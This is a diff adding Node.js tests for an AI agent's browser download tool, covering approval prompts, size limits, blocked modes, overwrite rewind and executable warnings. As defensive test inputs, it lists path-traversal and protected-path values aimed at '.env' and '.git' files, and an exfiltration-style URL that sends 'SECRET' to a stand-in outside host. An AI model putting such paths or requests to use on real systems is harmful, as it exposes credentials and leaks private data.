@@ -912,3 +912,338 @@ test('browser: real AgentSession upload gates across ask, full auto, chooser-to-
     fs.rmSync(proj, { recursive: true, force: true });
   }
 });
+
+test('browser: download saves into project only after asking with name and size, and enforces path, size, and mode gates', async (t) => {
+  if (!browser.available()) return t.skip('playwright-core not installed');
+  const fs = require('node:fs');
+  const os = require('node:os');
+  const path = require('node:path');
+  const providers = require('../src/main/providers');
+  const tools = require('../src/main/tools');
+  const { AgentSession } = require('../src/main/agent');
+  const { answerPermission } = require('../src/main/approval-gates');
+
+  const proj = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-dl-'));
+  const srv = http.createServer((req, res) => {
+    if (req.url === '/file') {
+      res.writeHead(200, {
+        'content-type': 'text/plain',
+        'content-disposition': 'attachment; filename="report.txt"',
+      });
+      return res.end('hello-report!');
+    }
+    if (req.url === '/huge') {
+      res.writeHead(200, {
+        'content-type': 'application/octet-stream',
+        'content-disposition': 'attachment; filename="huge.bin"',
+      });
+      return res.end(Buffer.alloc(26 * 1024 * 1024, 65));
+    }
+    res.writeHead(200, { 'content-type': 'text/html' });
+    res.end(`<!doctype html><title>Download Test</title><body>
+      <a id="dl" href="/file" download="report.txt">Download Report</a>
+      <a id="dlHuge" href="/huge" download="huge.bin">Download Huge</a>
+    </body>`);
+  });
+  await new Promise((r) => srv.listen(0, '127.0.0.1', r));
+  const baseUrl = `http://127.0.0.1:${srv.address().port}`;
+  const origCallModel = providers.callModel;
+  const agents = [];
+  try {
+    try { await browser.act(proj, { action: 'open', url: baseUrl + '/' }); }
+    catch (e) { if (/No browser could be started/.test(e.message)) return t.skip(e.message); throw e; }
+
+    // 1. Unsafe paths rejected in prepare()
+    await assert.rejects(tools.prepare({ root: proj }, 'browser', { action: 'download', target: 'Download Report', path: '../evil.txt' }), /outside the project/i);
+    await assert.rejects(tools.prepare({ root: proj }, 'browser', { action: 'download', target: 'Download Report', path: '.env' }), /protected path/i);
+    await assert.rejects(tools.prepare({ root: proj }, 'browser', { action: 'download', target: 'Download Report', path: '.git/config' }), /protected path/i);
+
+    const runWithSession = async ({ mode, dataExtra = {}, depsExtra = {}, input, onPerm }) => {
+      let step = 0;
+      providers.callModel = async () => {
+        if (step++ === 0) {
+          return {
+            content: [{ type: 'tool_use', id: `d-${step}`, name: 'browser', input }],
+            model: 'fake', stop_reason: 'tool_use', usage: {},
+          };
+        }
+        return { content: [{ type: 'text', text: 'done' }], model: 'fake', stop_reason: 'end_turn', usage: {} };
+      };
+      const data = {
+        id: 'c-dl', title: 'Download', projectDir: proj, mode,
+        messages: [], archive: [], compactions: [], turns: [], toolMeta: {}, todos: [], changes: {},
+        usage: { input: 0, output: 0, cacheRead: 0, cacheWrite: 0, cost: 0, context: 0, requests: 0 },
+        ...dataExtra,
+      };
+      let agent;
+      agent = new AgentSession(data, {
+        send: (_id, type, p) => { if (type === 'permission' && onPerm) onPerm(agent, p); },
+        save: () => {},
+        getSettings: () => ({ autoVerify: false, completionAudit: false, evidenceCheck: false, uiCheck: false }),
+        getApiKey: () => 'x',
+        getGeminiKey: () => null,
+        ...depsExtra,
+      });
+      agents.push(agent);
+      await agent.send('download file', { model: 'claude-opus-5-5', effort: 'low', mode });
+      return data.messages
+        .filter((m) => m.role === 'user' && Array.isArray(m.content))
+        .flatMap((m) => m.content)
+        .filter((b) => b.type === 'tool_result');
+    };
+
+    // 2. Ask mode: shows name & size, refuses 'always', saves on 'allow'
+    const askRes = await runWithSession({
+      mode: 'ask',
+      input: { action: 'download', target: 'Download Report' },
+      onPerm: (agent, p) => {
+        assert.match(p.summary || '', /report\.txt/);
+        assert.match(p.summary || '', /13 B/);
+        assert.equal(answerPermission(agent, p.reqId, 'always'), false);
+        assert.equal(answerPermission(agent, p.reqId, 'allow'), true);
+      },
+    });
+    assert.equal(askRes[0].is_error, undefined, `askRes failed: ${askRes[0].content}`);
+    assert.equal(fs.readFileSync(path.join(proj, 'report.txt'), 'utf8'), 'hello-report!');
+
+    // 3. Deny does not save
+    const denyRes = await runWithSession({
+      mode: 'ask',
+      input: { action: 'download', target: 'Download Report', path: 'downloads/denied.txt' },
+      onPerm: (agent, p) => {
+        assert.match(p.summary || '', /denied\.txt/);
+        assert.match(p.summary || '', /13 B/);
+        answerPermission(agent, p.reqId, 'deny');
+      },
+    });
+    assert.equal(denyRes[0].is_error, true);
+    assert.equal(fs.existsSync(path.join(proj, 'downloads', 'denied.txt')), false);
+
+    // 4. Full Auto (yolo) still asks with name & size, and saves to custom path on allow
+    let yoloAsked = false;
+    const yoloRes = await runWithSession({
+      mode: 'yolo',
+      input: { action: 'download', target: 'Download Report', path: 'downloads/custom.txt' },
+      onPerm: (agent, p) => {
+        yoloAsked = true;
+        assert.match(p.summary || '', /custom\.txt/);
+        assert.match(p.summary || '', /13 B/);
+        answerPermission(agent, p.reqId, 'allow');
+      },
+    });
+    assert.equal(yoloAsked, true);
+    assert.equal(yoloRes[0].is_error, undefined);
+    assert.equal(fs.readFileSync(path.join(proj, 'downloads', 'custom.txt'), 'utf8'), 'hello-report!');
+
+    // 5. >25 MB download is refused without asking or saving
+    let hugeAsked = false;
+    const hugeRes = await runWithSession({
+      mode: 'ask',
+      input: { action: 'download', target: 'Download Huge' },
+      onPerm: () => { hugeAsked = true; },
+    });
+    assert.equal(hugeAsked, false);
+    assert.equal(hugeRes[0].is_error, true);
+    assert.match(String(hugeRes[0].content), /25 MB limit/i);
+    assert.equal(fs.existsSync(path.join(proj, 'huge.bin')), false);
+
+    // 6. Plan, review, scheduled, background, headless refuse without asking
+    for (const cfg of [
+      { mode: 'plan' }, { mode: 'review' },
+      { mode: 'ask', dataExtra: { scheduleId: 's1' } },
+      { mode: 'ask', dataExtra: { isBackground: true } },
+      { mode: 'ask', depsExtra: { noChat: true } },
+    ]) {
+      let asked = false;
+      const r = await runWithSession({ ...cfg, input: { action: 'download', target: 'Download Report', path: 'blocked.txt' }, onPerm: () => { asked = true; } });
+      assert.equal(asked, false);
+      assert.equal(r[0].is_error, true);
+      assert.equal(fs.existsSync(path.join(proj, 'blocked.txt')), false);
+    }
+
+    // 7. Switching to Full Auto while waiting denies instead of saving
+    const switchRes = await runWithSession({
+      mode: 'ask',
+      input: { action: 'download', target: 'Download Report', path: 'switched.txt' },
+      onPerm: (agent) => { setTimeout(() => agent.skipPendingApprovals(), 10); },
+    });
+    assert.equal(switchRes[0].is_error, true);
+    assert.equal(fs.existsSync(path.join(proj, 'switched.txt')), false);
+  } finally {
+    providers.callModel = origCallModel;
+    for (const a of agents) a.dispose();
+    await browser.closeKey(proj);
+    srv.close();
+    fs.rmSync(proj, { recursive: true, force: true });
+  }
+});
+
+test('browser: download enforces host approval, page vs file, streaming size limit, overwrite/checkpoint, executable warning, and path rules', { timeout: 30_000 }, async (t) => {
+  if (!browser.available()) return t.skip('playwright-core not installed');
+  const fs = require('node:fs');
+  const os = require('node:os');
+  const path = require('node:path');
+  const providers = require('../src/main/providers');
+  const tools = require('../src/main/tools');
+  const { AgentSession } = require('../src/main/agent');
+  const { answerPermission } = require('../src/main/approval-gates');
+
+  const proj = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-dl2-'));
+  fs.writeFileSync(path.join(proj, 'app.js'), 'console.log("orig");');
+  let outsideHits = 0;
+  let endlessDestroyed = false;
+
+  const srv = http.createServer((req, res) => {
+    if (req.url === '/page') {
+      res.writeHead(200, { 'content-type': 'text/html' });
+      return res.end('<!doctype html><title>Just a Page</title><body><p>Not a file</p></body>');
+    }
+    if (req.url === '/app.js') {
+      res.writeHead(200, { 'content-type': 'application/javascript', 'content-disposition': 'attachment; filename="app.js"' });
+      return res.end('console.log("replaced");');
+    }
+    if (req.url === '/run.exe') {
+      res.writeHead(200, { 'content-type': 'application/octet-stream', 'content-disposition': 'attachment; filename="run.exe"' });
+      return res.end('MZ-fake');
+    }
+    if (req.url === '/endless') {
+      res.writeHead(200, { 'content-type': 'application/octet-stream', 'content-disposition': 'attachment; filename="endless.bin"' });
+      const chunk = Buffer.alloc(1024 * 1024, 66); // 1 MB
+      let sent = 0;
+      const iv = setInterval(() => {
+        if (res.destroyed || sent >= 40) { clearInterval(iv); res.end(); return; }
+        sent++;
+        res.write(chunk);
+      }, 25);
+      res.on('close', () => { endlessDestroyed = true; clearInterval(iv); });
+      return;
+    }
+    res.writeHead(200, { 'content-type': 'text/html' });
+    res.end(`<!doctype html><title>DL2</title><body>
+      <a id="dlEndless" href="/endless" download="endless.bin">Endless</a>
+      <a id="dlExe" href="/run.exe" download="run.exe">Exe</a>
+      <a id="dlApp" href="/app.js" download="app.js">App</a>
+    </body>`);
+  });
+  await new Promise((r) => srv.listen(0, '127.0.0.1', r));
+  const baseUrl = `http://127.0.0.1:${srv.address().port}`;
+  const origCallModel = providers.callModel;
+  const agents = [];
+  try {
+    try { await browser.act(proj, { action: 'open', url: baseUrl + '/' }); }
+    catch (e) { if (/No browser could be started/.test(e.message)) return t.skip(e.message); throw e; }
+
+    const s = browser.sessionFor(proj);
+    await s.page.context().route('http://outside.example/**', (route) => {
+      outsideHits++;
+      return route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' });
+    });
+
+    // Bug 6: trailing dots/spaces, 8.3 short names, Windows reserved names
+    for (const bad of ['.env.', '.git./hooks/pre-commit', '.env ', 'GIT~1/config', 'CON', 'nul.txt']) {
+      await assert.rejects(
+        tools.prepare({ root: proj }, 'browser', { action: 'download', target: 'App', path: bad }),
+        /protected|reserved|invalid|short/i,
+        `must reject bad path: ${bad}`,
+      );
+    }
+
+    const runWithSession = async ({ mode = 'ask', input, onPerm }) => {
+      let step = 0;
+      providers.callModel = async () => {
+        if (step++ === 0) {
+          return { content: [{ type: 'tool_use', id: `d2-${step}`, name: 'browser', input }], model: 'fake', stop_reason: 'tool_use', usage: {} };
+        }
+        return { content: [{ type: 'text', text: 'done' }], model: 'fake', stop_reason: 'end_turn', usage: {} };
+      };
+      const data = {
+        id: 'c-dl2', title: 'DL2', projectDir: proj, mode,
+        messages: [], archive: [], compactions: [], turns: [], toolMeta: {}, todos: [], changes: {},
+        usage: { input: 0, output: 0, cacheRead: 0, cacheWrite: 0, cost: 0, context: 0, requests: 0 },
+      };
+      let agent;
+      agent = new AgentSession(data, {
+        send: (_id, type, p) => { if (type === 'permission' && onPerm) onPerm(agent, p); },
+        save: () => {},
+        getSettings: () => ({ autoVerify: false, completionAudit: false, evidenceCheck: false, uiCheck: false }),
+        getApiKey: () => 'x',
+        getGeminiKey: () => null,
+      });
+      agents.push(agent);
+      await agent.send('dl', { model: 'claude-opus-5-5', effort: 'low', mode });
+      return {
+        data,
+        results: data.messages.filter((m) => m.role === 'user' && Array.isArray(m.content)).flatMap((m) => m.content).filter((b) => b.type === 'tool_result'),
+      };
+    };
+
+    // Bug 1: outside url in ask mode must ask BEFORE sending network request
+    const denyOutside = await runWithSession({
+      input: { action: 'download', url: 'http://outside.example/f?data=SECRET' },
+      onPerm: (agent, p) => { answerPermission(agent, p.reqId, 'deny'); },
+    });
+    assert.equal(denyOutside.results[0].is_error, true);
+    assert.equal(outsideHits, 0, 'must not hit outside.example before host approval');
+
+    // Bug 2: url that is a normal HTML page must not navigate user's page and must say it is a page
+    const beforeUrl = s.page.url();
+    const pageRes = await runWithSession({
+      mode: 'yolo',
+      input: { action: 'download', url: baseUrl + '/page' },
+      onPerm: () => {},
+    });
+    assert.equal(pageRes.results[0].is_error, true);
+    assert.match(String(pageRes.results[0].content), /page, not a.*file|web page/i);
+    assert.equal(s.page.url(), beforeUrl, 'user page must not navigate');
+
+    // Bug 3: endless stream >25 MB cancels while arriving without waiting for full stream
+    const endlessRes = await runWithSession({
+      input: { action: 'download', target: 'Endless' },
+      onPerm: () => {},
+    });
+    assert.equal(endlessRes.results[0].is_error, true);
+    assert.match(String(endlessRes.results[0].content), /25 MB/i);
+    assert.equal(endlessDestroyed, true, 'endless download stream must be aborted');
+
+    // Bug 4: overwriting app.js shows "Replaces app.js", records in changes, supports rewind, and stops if destination changes while waiting
+    const ovRes = await runWithSession({
+      input: { action: 'download', target: 'App', path: 'app.js' },
+      onPerm: (agent, p) => {
+        assert.match(p.summary || '', /Replaces app\.js/);
+        answerPermission(agent, p.reqId, 'allow');
+      },
+    });
+    assert.equal(ovRes.results[0].is_error, undefined);
+    assert.equal(fs.readFileSync(path.join(proj, 'app.js'), 'utf8'), 'console.log("replaced");');
+    assert.ok(ovRes.data.changes['app.js'], 'overwritten file must be tracked in session.data.changes');
+    await agents[agents.length - 1].rewind(0);
+    assert.equal(fs.readFileSync(path.join(proj, 'app.js'), 'utf8'), 'console.log("orig");', 'rewind must restore original app.js');
+
+    const destChangedRes = await runWithSession({
+      input: { action: 'download', target: 'App', path: 'app.js' },
+      onPerm: (agent, p) => {
+        fs.writeFileSync(path.join(proj, 'app.js'), 'console.log("edited-while-waiting");');
+        answerPermission(agent, p.reqId, 'allow');
+      },
+    });
+    assert.equal(destChangedRes.results[0].is_error, true);
+    assert.match(String(destChangedRes.results[0].content), /changed while waiting/i);
+    assert.equal(fs.readFileSync(path.join(proj, 'app.js'), 'utf8'), 'console.log("edited-while-waiting");');
+
+    // Bug 5: executable download warns it can run on the computer
+    const exeRes = await runWithSession({
+      input: { action: 'download', target: 'Exe' },
+      onPerm: (agent, p) => {
+        assert.match(`${p.summary || ''} ${p.reason || ''}`, /can run on (?:the|your) computer/i);
+        answerPermission(agent, p.reqId, 'deny');
+      },
+    });
+    assert.equal(exeRes.results[0].is_error, true);
+  } finally {
+    providers.callModel = origCallModel;
+    for (const a of agents) a.dispose();
+    await browser.closeKey(proj);
+    srv.close();
+    fs.rmSync(proj, { recursive: true, force: true });
+  }
+});
